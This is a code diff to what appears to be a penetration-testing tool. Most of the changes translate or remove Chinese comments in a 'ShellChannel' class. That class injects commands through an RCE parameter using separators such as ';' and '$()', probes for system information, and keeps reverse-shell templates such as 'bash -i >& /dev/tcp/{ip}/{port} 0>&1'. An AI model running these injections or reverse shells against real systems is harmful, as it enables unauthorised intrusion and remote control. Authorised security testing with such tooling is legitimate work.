@@ -20,7 +20,7 @@ from vulnclaw.core.scanner import safe_request
 from typing import Dict, List, Optional
 
 
-# P1-15：命令历史上限（只保留最近 N 条）
+# P1-15: Command history limit (only retain the most recent N entries)
 _COMMAND_HISTORY_LIMIT = 200
 
 
@@ -49,10 +49,8 @@ class ShellChannel:
     通过已确认的 RCE 漏洞参数，发送命令并解析输出。
     """
 
-    # 命令注入分隔符（按优先级排序）
     INJECT_SEPARATORS = [";", "|", "&&", "`", "$()", "%0a", "%0d%0a"]
 
-    # 系统信息提取命令
     INFO_COMMANDS = {
         "hostname": ["hostname", "cat /etc/hostname"],
         "whoami": ["whoami", "id"],
@@ -64,7 +62,6 @@ class ShellChannel:
         "env": ["env", "printenv"],
     }
 
-    # reverse shell 模板
     REVERSE_SHELLS = {
         "bash": "bash -i >& /dev/tcp/{ip}/{port} 0>&1",
         "python": (
@@ -130,7 +127,6 @@ class ShellChannel:
         parameter = finding.get("parameter", "cmd")
         method = finding.get("method", "GET")
 
-        # 找到最佳分隔符
         if self._best_separator is None:
             self._best_separator = await self._find_separator(finding)
 
@@ -139,25 +135,24 @@ class ShellChannel:
 
         logger.info(f"🖥️ [ShellChannel] 执行: {command} (sep={sep})")
 
-        # 发送 payload
         try:
             resp = await _send_payload(url, self.session, method, parameter, payload)
             output = resp.get("text", "")
 
-            # 记录历史
+            # Record history
             self._command_history.append({
                 "command": command,
                 "payload": payload,
                 "status": resp.get("status_code", 0),
                 "output_length": len(output),
             })
-            # P1-15：有界化（只保留最近 N 条，避免长会话无限堆积）
+            # P1-15: Bounded (only retain the most recent N, to avoid long session infinite stacking)
             if len(self._command_history) > _COMMAND_HISTORY_LIMIT:
                 del self._command_history[:-_COMMAND_HISTORY_LIMIT]
 
             return output
 
-        except Exception as exc:  # noqa: BLE001 - T15: 容错路径，单点异常不得中断主流程
+        except Exception as exc:  # noqa: BLE001 - T15: Fault-tolerant path, single-point exceptions must not interrupt the main process
             logger.warning(f"⚠️ [ShellChannel] 命令执行失败: {exc}")
             return ""
 
@@ -174,7 +169,6 @@ class ShellChannel:
         parameter = finding.get("parameter", "cmd")
         method = finding.get("method", "GET")
 
-        # 使用 echo 命令测试
         test_str = "DEEPSEC_TEST_OK"
         for sep in self.INJECT_SEPARATORS:
             payload = f"{sep}echo {test_str}"
@@ -183,7 +177,7 @@ class ShellChannel:
                 if test_str in resp.get("text", ""):
                     logger.info(f"🖥️ [ShellChannel] 有效分隔符: {sep}")
                     return sep
-            except Exception:  # noqa: BLE001 - T15: 容错路径，单点异常不得中断主流程
+            except Exception:  # noqa: BLE001 - T15: Fault-tolerant path, single-point exceptions must not interrupt the main process
                 continue
 
         logger.warning("⚠️ [ShellChannel] 未找到有效分隔符，使用默认 ;")
